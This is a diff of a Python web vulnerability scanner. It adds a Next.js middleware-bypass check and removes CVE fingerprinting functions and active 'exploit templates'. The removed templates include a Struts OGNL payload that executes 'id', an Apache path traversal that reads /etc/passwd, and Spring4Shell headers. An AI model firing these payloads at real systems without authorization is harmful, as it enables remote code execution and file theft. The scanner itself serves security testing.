+    "src/middleware:src/middleware:src/middleware:src/middleware:src/middleware",
+    "middleware",                                                             # 13.2 to 14.x
+    "src/middleware",
+    "pages/_middleware",                                                      # 12.x
+)
+_NEXT_MW_PATHS = ("/dashboard", "/admin", "/account", "/settings", "/profile", "/app", "/api/admin", "/")
+
+
+def _nextjs_middleware_bypass(base):
     """
-    Recent-CVE DETECTION templates (2024-2026), inspired by ProjectDiscovery's
-    nuclei-templates *-detect / version fingerprints.
+    CVE-2025-29927: does x-middleware-subrequest skip the middleware?
 
-    IMPORTANT: these are DETECTION-ONLY. They send benign requests and match on
-    server banners, exposed endpoints, or leaked version strings so a defender
-    can correlate the asset against a known CVE and verify their patch level.
-    They do NOT send exploit payloads, auth-bypass sequences, or RCE gadgets.
-    """
-    if not HAS_REQUESTS:
-        return []
-
-    import re as _re
-    import threading as _thr
-    findings = []
-    _tls = _thr.local()
-    H = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36", "Accept": "*/*"}
-    try:
-        import urllib3
-        urllib3.disable_warnings()
-    except Exception:
-        pass
-
-    # Fingerprint catch-all / WAF: error pages that echo the requested path make
-    # product-name matches fire on every check. Suppress those.
-    base_sigs = _catchall_baseline(domain)
-
-    # Homepage baseline — SPAs and catch-all vhosts serve the SAME index page for
-    # every unknown path. If a probe returns (almost) the homepage, the path does
-    # not really exist, so nothing found in it counts as evidence.
-    _home = {"size": -1, "text": ""}
-    try:
-        _hr = requests.get(f"https://{domain}", headers=H, timeout=6,
-                           verify=False, allow_redirects=True)
-        _home["size"] = len(_hr.content)
-        _home["text"] = (_hr.text or "")[:4000]
-    except Exception:
-        pass
-
-    def fetch(path, port=None, timeout=6, method="GET"):
-        for sch in ("https", "http"):
-            host = f"{sch}://{domain}" + (f":{port}" if port else "")
-            try:
-                fn = requests.head if method == "HEAD" else requests.get
-                r = fn(host + path, headers=H, timeout=timeout,
-                       verify=False, allow_redirects=False)
-                try:
-                    _tls.size = len(r.content)
-                    _tls.path = path
-                    _tls.generic = (
-                        _is_catchall(r, base_sigs)
-                        or _looks_soft_404(r)
-                        or _same_as_homepage(r)
-                    )
-                except Exception:
-                    _tls.size = ""; _tls.generic = False; _tls.path = ""
-                return r, host
-            except Exception:
-                continue
-        return None, None
-
-    def _same_as_homepage(r):
-        """True if this response is just the homepage served for an unknown path."""
-        try:
-            if _home["size"] < 0 or r.status_code != 200:
-                return False
-            if abs(len(r.content) - _home["size"]) <= max(64, _home["size"] * 0.02):
-                return True
-            a, b = (r.text or "")[:1500], _home["text"][:1500]
-            return bool(a) and a == b
-        except Exception:
-            return False
-
-    def rec(name, severity, cve, url, description, size=None):
-        # Skip anything derived from a catch-all / soft-404 / homepage response.
-        if getattr(_tls, "generic", False):
-            return
-        findings.append({
-            "name": name, "severity": severity, "path": "",
-            "url": url, "description": f"{description} [{cve}]",
-            "status": "", "size": size if size is not None else getattr(_tls, "size", ""),
-            "source": "recent_cve",
-        })
-
-    def usable(r):
-        """A response is usable as evidence only if it exists, isn't a
-        catch-all/soft-404/homepage echo, and carries real content."""
-        if r is None:
-            return False
-        if getattr(_tls, "generic", False):
-            return False
-        try:
-            if r.status_code >= 500 or len(r.content) < 40:
-                return False
-        except Exception:
-            return False
-        return True
-
-    def evidence(r, n=4000):
-        """Headers + body with every form of the requested path scrubbed out, so
-        a server echoing the URL can never be mistaken for the product itself.
-        (This is what previously caused phantom 'Wazuh'/'Fortinet' findings:
-        a redirect Location or 404 page repeating /app/wazuh or /remote/login.)"""
-        try:
-            txt = (r.text or "")[:n]
-        except Exception:
-            txt = ""
-        hdr = hdrs(r)
-        blob = hdr + " " + txt
-        for variant in _path_variants(getattr(_tls, "path", "")):
-            blob = blob.replace(variant, " ")
-            blob = blob.replace(variant.upper(), " ")
-        # also scrub the domain itself (e.g. wazuh-shop.com must not match "wazuh")
-        blob = blob.replace(domain, " ")
-        base = domain.split(".")[0]
-        if len(base) >= 3:
-            blob = blob.replace(base, " ")
-        return blob.lower()
-
-    def body(r, n=4000):
-        # Kept for callers that only need the (path-scrubbed) body text.
-        try:
-            txt = (r.text or "")[:n]
-        except Exception:
-            return ""
-        for variant in _path_variants(getattr(_tls, "path", "")):
-            txt = txt.replace(variant, " ")
-        return txt
-
-    def hdrs(r):
-        try:
-            return " ".join(f"{k}: {v}" for k, v in r.headers.items())
-        except Exception:
-            return ""
-
-    # ── CVE-2026-41940 · cPanel & WHM pre-auth bypass (CISA KEV, ITW) ──
-    def c_cpanel():
-        for port, svc in ((2083, "cPanel"), (2087, "WHM")):
-            try:
-                r = requests.get(f"https://{domain}:{port}/login/", headers=H,
-                                 timeout=4, verify=False, allow_redirects=False)
-                try:
-                    _tls.size = len(r.content)
-                    _tls.generic = False
-                    _tls.path = f":{port}/login/"
-                except Exception:
-                    _tls.size = ""; _tls.generic = False; _tls.path = ""
-            except Exception:
-                continue
-            blob = (hdrs(r) + body(r, 3000)).lower()
-            if any(k in blob for k in ("cpsrvd", "cpanel", "whostmgr", "whm login")):
-                rec(f"{svc} Login Panel Exposed", "high", "CVE-2026-41940",
-                    f"https://{domain}:{port}/login/",
-                    f"{svc} exposed on port {port}. All builds after 11.40 are affected by a "
-                    f"pre-auth authentication bypass actively exploited in the wild — verify the "
-                    f"host runs a patched cPanel build (>= 11.130 / 110.0.114 for EOL OSes)")
-                return
-
-    # ── CVE-2025-29927 + CVE-2025-55182 · Next.js (mw auth bypass / RSC RCE) ──
-    def c_nextjs():
-        r, host = fetch("/")
-        if r is None:
-            return
-        h = hdrs(r).lower()
-        if "next.js" in h or "x-nextjs" in h or "/_next/static" in body(r, 6000):
-            m = _re.search(r'next\.js[/ ]([\d.]+)', h)
-            ver = m.group(1) if m else "unknown"
-            rec(f"Next.js Detected ({ver})", "medium", "CVE-2025-29927/CVE-2025-55182",
-                host + "/",
-                "Next.js application fingerprinted. Verify it is patched against the middleware "
-                "authorization bypass (CVE-2025-29927) and the React Server Components "
-                "deserialization RCE (CVE-2025-55182)")
-
-    # ── CVE-2025-64446 · Fortinet FortiWeb / FortiOS management exposure ──
-    def c_fortinet():
-        for path in ("/remote/login", "/login"):
-            r, host = fetch(path, timeout=5)
-            if not usable(r):
-                continue
-            blob = evidence(r, 3000)
-            if "fortiweb" in blob:
-                rec("FortiWeb Management Exposed", "high", "CVE-2025-64446",
-                    host + path,
-                    "FortiWeb interface exposed. Verify patch for the actively-exploited "
-                    "authentication bypass / path traversal (CISA KEV)")
-                return
-            # Require an explicit Fortinet product string. A path echo such as
-            # "/remote/login" appearing in a redirect Location or error page is
-            # NOT evidence — that produced false positives on ordinary sites.
-            if "fortigate" in blob or "fortios" in blob or "fortinet" in blob:
-                rec("Fortinet Portal Exposed", "medium", "FORTI-KEV",
-                    host + path,
-                    "Fortinet SSL-VPN / management portal exposed. Review against recent FortiOS "
-                    "KEVs and confirm current firmware")
-                return
-
-    # ── CVE-2025-4427/4428 EPMM · CVE-2025-22457 Connect Secure · Ivanti ──
-    def c_ivanti():
-        for path, prod in (("/mifs/login.jsp", "Ivanti EPMM (MobileIron)"),
-                           ("/dana-na/auth/url_default/welcome.cgi", "Ivanti Connect Secure")):
-            r, host = fetch(path, timeout=5)
-            if not usable(r):
-                continue
-            blob = evidence(r, 3000)
-            # A bare status code proves nothing — require an Ivanti product string.
-            if not any(k in blob for k in ("ivanti", "mobileiron", "mifs", "pulse secure",
-                                           "dana-na", "connect secure", "welcome.cgi")):
-                continue
-            if True:
-                cve = "CVE-2025-4427/4428" if "EPMM" in prod else "CVE-2025-22457"
-                rec(f"{prod} Exposed", "high", cve, host + path,
-                    f"{prod} endpoint reachable. Verify patch level — recent Ivanti RCE/auth "
-                    f"chains are on CISA KEV")
-                return
-
-    # ── CVE-2025-0108 · Palo Alto PAN-OS mgmt / GlobalProtect auth bypass ──
-    def c_paloalto():
-        for path in ("/global-protect/login.esp", "/php/login.php"):
-            r, host = fetch(path, timeout=5)
-            if usable(r) and any(k in evidence(r, 3000) for k in
-                                 ("globalprotect", "global-protect", "pan-os", "palo alto")):
-                rec("Palo Alto PAN-OS / GlobalProtect Exposed", "high", "CVE-2025-0108",
-                    host + path,
-                    "PAN-OS management / GlobalProtect portal exposed. Verify patch for the "
-                    "management-interface authentication bypass (CISA KEV)")
-                return
-
-    # ── CVE-2025-31161 · CrushFTP authentication bypass (KEV) ──
-    def c_crushftp():
-        r, host = fetch("/WebInterface/login.html", timeout=5)
-        if usable(r) and "crushftp" in evidence(r, 3000):
-            rec("CrushFTP Web Interface Exposed", "high", "CVE-2025-31161",
-                host + "/WebInterface/login.html",
-                "CrushFTP admin interface exposed. Verify patch for the unauthenticated "
-                "auth-bypass / account-takeover flaw (CISA KEV)")
-
-    # ── CVE-2025-32432 · Craft CMS remote code execution ──
-    def c_craftcms():
-        r, host = fetch("/")
-        if r is None:
-            return
-        h = hdrs(r).lower()
-        if "craft cms" in h or "craftcms" in h:
-            rec("Craft CMS Detected", "high", "CVE-2025-32432", host + "/",
-                "Craft CMS fingerprinted via headers. Verify patch for the unauthenticated "
-                "RCE in the asset-transform / image endpoint")
-
-    # ── CVE-2025-31324 · SAP NetWeaver Visual Composer upload RCE (KEV) ──
-    def c_sap():
-        path = "/developmentserver/metadatauploader"
-        r, host = fetch(path, timeout=6)
-        if usable(r) and r.status_code in (200, 405) and any(
-                k in evidence(r, 3000) for k in ("sap", "netweaver", "visual composer",
-                                                 "j2ee", "metadatauploader", "com.sap")):
-            rec("SAP NetWeaver Visual Composer Endpoint Exposed", "critical",
-                "CVE-2025-31324", host + path,
-                "The Visual Composer metadata-uploader endpoint is reachable. This is the "
-                "vector for an unauthenticated file-upload RCE actively exploited in the wild "
-                "(CISA KEV) — confirm the SAP note is applied")
-
-    # ── CVE-2025-53770 · Microsoft SharePoint on-prem "ToolShell" RCE (KEV) ──
-    def c_sharepoint():
-        r, host = fetch("/_layouts/15/start.aspx", timeout=6)
-        if r is None:
-            r, host = fetch("/", timeout=6)
-        if r is None:
-            return
-        h = hdrs(r)
-        m = _re.search(r'microsoftsharepointteamservices:\s*([\d.]+)', h, _re.I)
-        if m or "sharepoint" in (h + body(r, 2000)).lower():
-            ver = m.group(1) if m else "unknown"
-            rec(f"Microsoft SharePoint Detected ({ver})", "high", "CVE-2025-53770",
-                host + "/",
-                "On-prem SharePoint fingerprinted. Verify patch for the 'ToolShell' "
-                "unauthenticated deserialization RCE actively exploited in the wild (CISA KEV)")
-
-    # ── CVE-2025-24813 · Apache Tomcat partial-PUT RCE (version fingerprint) ──
-    def c_tomcat():
-        r, host = fetch("/docs/", timeout=5)
-        blob = (hdrs(r) + body(r, 3000)) if r is not None else ""
-        m = _re.search(r'Apache Tomcat/?[ ]?([\d.]+)', blob)
-        if r is not None and ("Apache-Coyote" in hdrs(r) or "Apache Tomcat" in blob):
-            ver = m.group(1) if m else "unknown"
-            rec(f"Apache Tomcat Detected ({ver})", "medium", "CVE-2025-24813",
-                host + "/docs/",
-                "Tomcat fingerprinted. If the default servlet allows writes, versions before "
-                "9.0.99 / 10.1.35 / 11.0.3 are vulnerable to a partial-PUT deserialization RCE")
-
-    # ── CVE-2025-49113 · Roundcube post-auth RCE (version fingerprint) ──
-    def c_roundcube():
-        for path in ("/CHANGELOG.md", "/"):
-            r, host = fetch(path, timeout=5)
-            if r is None:
-                continue
-            if not usable(r):
-                continue
-            blob = body(r, 4000)
-            if "roundcube" in evidence(r, 4000):
-                m = _re.search(r'([\d]+\.[\d]+\.[\d]+)', blob)
-                ver = m.group(1) if m else "unknown"
-                rec(f"Roundcube Webmail Detected ({ver})", "high", "CVE-2025-49113",
-                    host + path,
-                    "Roundcube fingerprinted. Versions before 1.5.10 / 1.6.11 are vulnerable to "
-                    "a post-auth object-injection RCE — verify patch level")
-                return
-
-    # ── CVE-2024-4577 · PHP-CGI argument injection (Windows) — fingerprint ──
-    def c_php_cgi():
-        r, host = fetch("/", timeout=5)
-        if r is None:
-            return
-        h = hdrs(r)
-        mp = _re.search(r'PHP/([\d.]+)', h)
-        if mp and ("win" in h.lower() or "microsoft-iis" in h.lower()):
-            rec(f"PHP {mp.group(1)} on Windows", "medium", "CVE-2024-4577",
-                host + "/",
-                "PHP on a Windows stack. If PHP runs in CGI mode, it may be vulnerable to the "
-                "argument-injection RCE (CISA KEV) — verify configuration and patch")
-
-    # ── CVE-2025-54253/54251 · Adobe Experience Manager Forms ──
-    def c_aem():
-        for path in ("/etc.clientlibs/", "/system/console", "/libs/granite/core/content/login.html"):
-            r, host = fetch(path, timeout=5)
-            # "aem" alone is far too short a token — it matches ordinary words
-            # on unrelated sites. Require an unambiguous AEM fingerprint.
-            if usable(r) and any(k in evidence(r, 3000) for k in
-                                 ("adobe experience manager", "/etc/clientlibs",
-                                  "granite.csrf", "cq-editor", "day-servlet",
-                                  "/libs/granite", "adobedtm")):
-                rec("Adobe Experience Manager Exposed", "high", "CVE-2025-54253/54251",
-                    host + path,
-                    "AEM fingerprinted. Verify patch for the AEM Forms misconfiguration / "
-                    "deserialization chain (CISA KEV)")
-                return
-
-    # ── CVE-2025-61882 · Oracle E-Business Suite RCE (KEV) ──
-    def c_oracle_ebs():
-        for path in ("/OA_HTML/AppsLogin", "/OA_HTML/AppsLocalLogin.jsp"):
-            r, host = fetch(path, timeout=5)
-            if usable(r) and r.status_code in (200, 302) and any(
-                    k in evidence(r, 2500) for k in ("oracle", "e-business", "ebs", "apps login")):
-                rec("Oracle E-Business Suite Exposed", "critical", "CVE-2025-61882",
-                    host + path,
-                    "Oracle EBS login exposed. Verify the October 2025 emergency patch for the "
-                    "unauthenticated RCE actively exploited in the wild (CISA KEV)")
-                return
-
-    # ── Jenkins version leak (X-Jenkins header) → CVE correlation ──
-    def c_jenkins():
-        r, host = fetch("/login", timeout=5)
-        if r is None:
-            r, host = fetch("/", timeout=5)
-        if r is None:
-            return
-        ver = r.headers.get("X-Jenkins", "") if hasattr(r, "headers") else ""
-        if ver:
-            rec(f"Jenkins Detected ({ver})", "medium", "JENKINS-VER",
-                host + "/",
-                "Jenkins version leaked via X-Jenkins header. Correlate against advisories — "
-                "e.g. CVE-2024-23897 (arbitrary file read) affects older LTS lines")
-
-    # ── Grafana version leak (/api/health) → CVE correlation ──
-    def c_grafana():
-        r, host = fetch("/api/health", timeout=5)
-        if r is not None and r.status_code == 200 and "version" in body(r, 1000).lower():
-            m = _re.search(r'"version"\s*:\s*"([\d.]+)"', body(r, 1000))
-            ver = m.group(1) if m else "unknown"
-            rec(f"Grafana Detected ({ver})", "low", "GRAFANA-VER",
-                host + "/api/health",
-                "Grafana version exposed via /api/health. Correlate against advisories "
-                "(e.g. CVE-2021-43798 path traversal on older builds)")
-
-    # ── CVE-2025-30208 · Vite dev server exposed in production ──
-    def c_vite():
-        r, host = fetch("/@vite/client", timeout=5)
-        if usable(r) and r.status_code == 200 and "vite" in evidence(r, 2500) \
-           and any(k in evidence(r, 2500) for k in ("hmr", "import", "createhotcontext", "__vite")):
-            rec("Vite Dev Server Exposed", "high", "CVE-2025-30208",
-                host + "/@vite/client",
-                "A Vite development server is exposed publicly. Dev servers before the fix are "
-                "vulnerable to arbitrary file read via crafted query strings — it should never "
-                "be internet-facing")
-
-    # ── CVE-2025-3248 · Langflow unauthenticated RCE ──
-    def c_langflow():
-        for path in ("/api/v1/version", "/health"):
-            r, host = fetch(path, timeout=5)
-            if usable(r) and "langflow" in evidence(r, 2500):
-                rec("Langflow Exposed", "critical", "CVE-2025-3248", host + path,
-                    "Langflow instance exposed. Versions before 1.3.0 have an unauthenticated "
-                    "code-execution flaw in the /validate/code endpoint (CISA KEV)")
-                return
-
-    # ── CVE-2025-24016 · Wazuh dashboard/server RCE ──
-    def c_wazuh():
-        r, host = fetch("/app/wazuh", timeout=5)
-        if not usable(r):
-            return
-        blob = evidence(r, 3000)
-        # "wazuh" must appear in the response itself — not merely echoed back
-        # from the requested path (evidence() scrubs the path), and the page
-        # must look like the actual dashboard.
-        if "wazuh" in blob and any(k in blob for k in
-                                   ("kibana", "opensearch", "elastic", "dashboard",
-                                    "wazuh-app", "app/wazuh", "wzd", "security information")):
-            rec("Wazuh Dashboard Exposed", "high", "CVE-2025-24016", host + "/app/wazuh",
-                "Wazuh fingerprinted. Versions 4.4.0–4.9.0 are affected by an unsafe "
-                "deserialization RCE in the server API — verify patch level")
-
-    checks = [c_cpanel, c_nextjs, c_fortinet, c_ivanti, c_paloalto, c_crushftp,
-              c_craftcms, c_sap, c_sharepoint, c_tomcat, c_roundcube,
-              c_php_cgi, c_aem, c_oracle_ebs, c_jenkins, c_grafana, c_vite,
-              c_langflow, c_wazuh]
-
-    def _safe(fn):
-        try:
-            fn()
-        except Exception:
-            pass
-
-    with concurrent.futures.ThreadPoolExecutor(max_workers=12) as ex:
-        list(ex.map(_safe, checks))
-
-    return findings
-
-
-def _nuclei_exploit_templates(domain):
-    """
-    CVE-based and version-detection templates inspired by top Nuclei templates.
-    Each check does an HTTP probe + content matching, exactly like Nuclei YAML templates.
-    Categories:
-      - Version fingerprinting (software/version leak → CVE correlation)
-      - WordPress plugin/theme CVEs (most common web vulns)
-      - Popular CMS exploits (Drupal, Joomla, Magento)
-      - Framework exploits (Laravel, Django, Spring, Rails)
-      - Exposed admin + default credentials indicators
-      - SSRF / open redirect detection
-      - Deserialization indicators
+    Only paths the middleware visibly guards are tried (a redirect or 401/403
+    without the header). A bypass counts only when the header turns that into a
+    200, the result is stable when repeated, and the guarded answer comes back
+    once the header is dropped. Verified on Next.js 15.2.2 (bypassed) and
+    15.5.7 (not).
     """
     if not HAS_REQUESTS:
-        return []
-
-    findings = []
-    base_https = f"https://{domain}"
-    base_http  = f"http://{domain}"
-
-    import re as _re
-    import threading as _thr
-    _tls = _thr.local()   # per-thread last-response size (safe under parallelism)
-
-    UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36"
-    HEADERS = {"User-Agent": UA, "Accept": "*/*"}
-
-    # Fingerprint hosts that answer every path with the same page, so a probe
-    # against a non-existent path can't be mistaken for a real exposure.
-    _ex_sigs = _catchall_baseline(domain)
-
-    def probe(path, method="GET", data=None, extra_headers=None, timeout=6, schemes=None):
-        """Single HTTP probe, returns (response, base_url) or (None, None).
-        Responses that are catch-all pages or soft-404s (HTTP 200 whose body
-        says 'not found') are rejected — they are not evidence of anything."""
-        for base in (schemes or [base_https, base_http]):
-            try:
-                h = dict(HEADERS)
-                if extra_headers:
-                    h.update(extra_headers)
-                if method == "POST":
-                    r = requests.post(f"{base}{path}", data=data, headers=h,
-                                      timeout=timeout, verify=False, allow_redirects=False)
-                else:
-                    r = requests.get(f"{base}{path}", headers=h,
-                                     timeout=timeout, verify=False, allow_redirects=False)
-                try:
-                    _tls.size = len(r.content)
-                except Exception:
-                    _tls.size = ""
-                if path not in ("", "/") and (_is_catchall(r, _ex_sigs) or _looks_soft_404(r)):
-                    return None, None
-                return r, base
-            except Exception:
-                pass
-        return None, None
-
-    def add(name, severity, path, description, cve=None, base=base_https, size=None):
-        findings.append({
-            "name":        name,
-            "severity":    severity,
-            "path":        path,
-            "url":         f"{base}{path}",
-            "description": description + (f" [{cve}]" if cve else ""),
-            "status":      "",
-            "size":        size if size is not None else getattr(_tls, "size", ""),
-            "source":      "exploit_template",
-        })
-
-    def matches(text, *patterns):
-        return any(_re.search(p, text, _re.I) for p in patterns)
-
-    # ═══════════════════════════════════════════════════════
-    # 1. VERSION DETECTION — fingerprint software from responses
-    # ═══════════════════════════════════════════════════════
-
-    # WordPress version detection
-    r, base = probe("/feed/")
-    if r and r.status_code == 200:
-        m = _re.search(r'<generator>https?://wordpress\.org/\?v=([\d.]+)</generator>', r.text)
-        if m:
-            ver = m.group(1)
-            findings.append({
-                "name":        f"WordPress {ver} Detected",
-                "severity":    "info",
-                "path":        "/feed/",
-                "url":         f"{base}/feed/",
-                "description": f"WordPress version {ver} identified via /feed/ generator tag. Check for known CVEs for this version.",
-                "status":      200,
-                "size":        len(r.content),
-                "source":      "version_detection",
-            })
-
-    # WordPress readme version
-    r, base = probe("/readme.html")
-    if r and r.status_code == 200:
-        m = _re.search(r'[Vv]ersion\s+([\d.]+)', r.text)
-        if m:
-            findings.append({
-                "name":     f"WordPress {m.group(1)} Version Leak",
-                "severity": "info",
-                "path":     "/readme.html",
-                "url":      f"{base}/readme.html",
-                "description": f"WordPress version {m.group(1)} exposed in readme.html",
-                "status":   200,
-                "size":     len(r.content),
-                "source":   "version_detection",
-            })
-
-    # Drupal version
-    r, base = probe("/CHANGELOG.txt")
-    if r and r.status_code == 200 and "Drupal" in r.text:
-        m = _re.search(r'Drupal ([\d.]+)', r.text)
-        ver = m.group(1) if m else "unknown"
-        add(f"Drupal {ver} Changelog Exposed", "medium", "/CHANGELOG.txt",
-            f"Drupal version {ver} revealed via CHANGELOG.txt")
-
-    r, base = probe("/core/CHANGELOG.txt")
-    if r and r.status_code == 200 and "Drupal" in r.text:
-        m = _re.search(r'Drupal ([\d.]+)', r.text)
-        ver = m.group(1) if m else "unknown"
-        add(f"Drupal {ver} Core Changelog", "medium", "/core/CHANGELOG.txt",
-            f"Drupal version {ver} via core/CHANGELOG.txt")
-
-    # Joomla version
-    for path in ["/administrator/manifests/files/joomla.xml", "/language/en-GB/en-GB.xml"]:
-        r, base = probe(path)
-        if r and r.status_code == 200:
-            m = _re.search(r'<version>([\d.]+)</version>', r.text)
-            if m:
-                add(f"Joomla {m.group(1)} Version Exposed", "medium", path,
-                    f"Joomla version {m.group(1)} exposed in manifest file")
-                break
-
-    # Magento version
-    r, base = probe("/magento_version")
-    if r and r.status_code == 200:
-        add("Magento Version Exposed", "medium", "/magento_version",
-            f"Magento version info: {r.text[:100]}")
-
-    r, base = probe("/RELEASE_NOTES.txt")
-    if r and r.status_code == 200 and matches(r.text, "Magento"):
-        add("Magento Release Notes Exposed", "medium", "/RELEASE_NOTES.txt",
-            "Magento version leaked via RELEASE_NOTES.txt")
-
-    # Laravel version via exception page
-    r, base = probe("/_ignition/health-check")
-    if r and r.status_code == 200 and matches(r.text, "laravel", "ignition"):
-        add("Laravel Ignition Health Check", "high", "/_ignition/health-check",
-            "Laravel Ignition debug endpoint is exposed")
-
-    # Laravel Ignition RCE — CVE-2021-3129
-    r, base = probe("/_ignition/execute-solution")
-    if r and r.status_code in (200, 405, 500):
-        body = r.text[:500]
-        if matches(body, "ignition", "solution", "runnable"):
-            add("Laravel Ignition RCE Endpoint", "critical", "/_ignition/execute-solution",
-                "Laravel Ignition /_ignition/execute-solution potentially exposed (CVE-2021-3129)",
-                cve="CVE-2021-3129")
-
-    # Spring Boot version via /info
-    r, base = probe("/info")
-    if r and r.status_code == 200:
-        try:
-            j = r.json()
-            if "build" in j or "spring" in str(j).lower():
-                ver = j.get("build", {}).get("version", "unknown")
-                add(f"Spring Boot /info Exposed (v{ver})", "medium", "/info",
-                    f"Spring Boot /info endpoint exposes version: {ver}")
-        except Exception:
-            pass
-
-    # Apache Struts version detection
-    r, base = probe("/struts/webconsole.html")
-    if r and r.status_code == 200:
-        add("Apache Struts Webconsole Exposed", "critical", "/struts/webconsole.html",
-            "Apache Struts developer console is accessible")
-
-    # ═══════════════════════════════════════════════════════
-    # 2. WORDPRESS PLUGIN CVEs (top 20 most exploited)
-    # ═══════════════════════════════════════════════════════
-
-    wp_plugin_checks = [
-        # (path_indicator, plugin_name, severity, description, cve)
-        ("/wp-content/plugins/all-in-one-seo-pack/", "All-in-One SEO", "medium",
-         "AIOSEO plugin detected — check for SQLi CVEs", "CVE-2022-0422"),
-        ("/wp-content/plugins/contact-form-7/", "Contact Form 7", "medium",
-         "CF7 detected — check for file upload bypass", "CVE-2020-35489"),
-        ("/wp-content/plugins/wp-file-manager/", "WP File Manager", "critical",
-         "WP File Manager plugin detected — unauthenticated file upload (CVE-2020-25213)",
-         "CVE-2020-25213"),
-        ("/wp-content/plugins/duplicator/installer/", "Duplicator Installer",
-         "critical", "Duplicator installer left accessible — info disclosure", "CVE-2020-11738"),
-        ("/wp-content/plugins/woocommerce/", "WooCommerce", "info",
-         "WooCommerce detected — ensure updated to latest version", None),
-        ("/wp-content/plugins/elementor/", "Elementor", "info",
-         "Elementor detected — check for stored XSS CVEs", None),
-        ("/wp-content/plugins/revslider/", "Revolution Slider", "critical",
-         "Revolution Slider detected — LFI/arbitrary file read", "CVE-2014-9734"),
-        ("/wp-content/plugins/gravityforms/", "Gravity Forms", "medium",
-         "Gravity Forms detected — check for unauthenticated file upload", None),
-        ("/wp-content/plugins/backup-backup/", "Backup Migration", "high",
-         "Backup plugin detected — path traversal vulnerability", "CVE-2023-6553"),
-        ("/wp-content/plugins/wp-automatic/", "WP Automatic", "critical",
-         "WP Automatic plugin detected — SQLi vulnerability", "CVE-2024-27956"),
-        ("/wp-content/plugins/litespeed-cache/", "LiteSpeed Cache", "high",
-         "LiteSpeed Cache detected — unauthenticated account takeover", "CVE-2024-28000"),
-        ("/wp-content/plugins/really-simple-ssl/", "Really Simple SSL", "critical",
-         "Really Simple SSL detected — auth bypass (2FA bypass)", "CVE-2024-10924"),
-        ("/wp-content/plugins/the-events-calendar/", "The Events Calendar", "medium",
-         "Events Calendar detected — SQLi vulnerability", "CVE-2024-8275"),
-        ("/wp-content/plugins/anti-spam/", "Formidable Forms/Anti-Spam", "high",
-         "Plugin detected — check for privilege escalation", None),
-        ("/wp-content/plugins/wpforms-lite/", "WPForms", "medium",
-         "WPForms detected — check for email injection", None),
-    ]
-
-    # Baseline for a NON-existent plugin path — the server's default behaviour
-    # for /wp-content/plugins/<anything>/. Real plugins must respond differently.
-    import random as _rnd, string as _s
-    _plugin_base_sigs = _catchall_baseline(domain, prefix="/wp-content/plugins")
-
-    def _confirm_plugin(base, path):
-        """Confirm a plugin really exists by fetching a known in-plugin file
-        (readme.txt) that returns real content, not the catch-all page."""
-        for f in ("readme.txt", "README.txt"):
-            try:
-                rr = requests.get(f"{base}{path}{f}", headers=HEADERS, timeout=5,
-                                  verify=False, allow_redirects=False)
-                if rr.status_code == 200 and not _is_catchall(rr, _plugin_base_sigs) \
-                   and not _looks_like_html(rr.content) \
-                   and _re.search(r'(?i)(stable tag|=== |contributors:|plugin name)', rr.text[:2000]):
-                    return len(rr.content)
-            except Exception:
-                pass
         return None
-
-    def check_wp_plugin(item):
-        path, name, sev, desc, cve = item
-        r, base = probe(path)
-        if not r:
-            return None
-        # Redirects (301/302) and catch-all responses are NOT evidence a plugin exists.
-        if r.status_code in (301, 302, 307, 308):
-            return None
-        if _is_catchall(r, _plugin_base_sigs):
-            return None
-        # Directory listing (200 non-HTML-homepage) or a specific 403 that differs
-        # from the baseline suggests the plugin dir exists — confirm via readme.
-        if r.status_code not in (200, 403):
-            return None
-        confirmed_size = _confirm_plugin(base, path)
-        if confirmed_size is None:
-            # Not confirmed. Only keep a 200 that is clearly a directory index
-            # (Apache "Index of") — otherwise drop to avoid false positives.
-            if r.status_code == 200 and _re.search(r'(?i)index of .*/wp-content/plugins', r.text[:1000]):
-                pass
-            else:
-                return None
-        return {
-            "name":        f"{name} Plugin Detected",
-            "severity":    sev,
-            "path":        path,
-            "url":         f"{base}{path}",
-            "description": desc,
-            "status":      r.status_code,
-            "size":        confirmed_size if confirmed_size is not None else len(r.content),
-            "source":      "wp_plugin_cve",
-            "cve":         cve or "",
-        }
-
-    with concurrent.futures.ThreadPoolExecutor(max_workers=10) as ex:
-        wp_results = list(ex.map(check_wp_plugin, wp_plugin_checks))
-    findings.extend([r for r in wp_results if r])
-
-    # ═══════════════════════════════════════════════════════
-    # 3. POPULAR CVE EXPLOIT TEMPLATES
-    # ═══════════════════════════════════════════════════════
-
-    # CVE-2017-5638 — Apache Struts RCE (Content-Type injection)
-    r, base = probe("/", extra_headers={
-        "Content-Type": "%{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#q=@org.apache.commons.io.IOUtils@toString(@java.lang.Runtime@getRuntime().exec('id').getInputStream())).(#q)}"
-    })
-    if r and r.status_code != 400:
-        body = r.text[:200]
-        if matches(body, r'uid=\d+', "root", "www-data"):
-            add("Apache Struts RCE (CVE-2017-5638)", "critical", "/",
-                "Apache Struts Content-Type OGNL injection RCE confirmed",
-                cve="CVE-2017-5638", base=base)
-
-    # CVE-2021-41773 — Apache HTTP Server Path Traversal
-    r, base = probe("/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd")
-    if r and r.status_code == 200 and matches(r.text, r"root:.*:/bin/"):
-        add("Apache Path Traversal RCE (CVE-2021-41773)", "critical",
-            "/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd",
-            "Apache 2.4.49 path traversal - /etc/passwd readable",
-            cve="CVE-2021-41773", base=base)
-
-    # CVE-2022-22965 — Spring4Shell
-    r, base = probe("/", extra_headers={
-        "suffix": "%>//",
-        "c1":     "Runtime",
-        "c2":     "<%",
-        "DNT":    "1",
-    })
-    if r and r.status_code in (200, 400, 500):
-        r2, base2 = probe("/shell.jsp")
-        if r2 and r2.status_code == 200:
-            add("Spring4Shell (CVE-2022-22965)", "critical", "/shell.jsp",
-                "Spring Framework RCE - shell.jsp may have been created",
-                cve="CVE-2022-22965", base=base2)
-
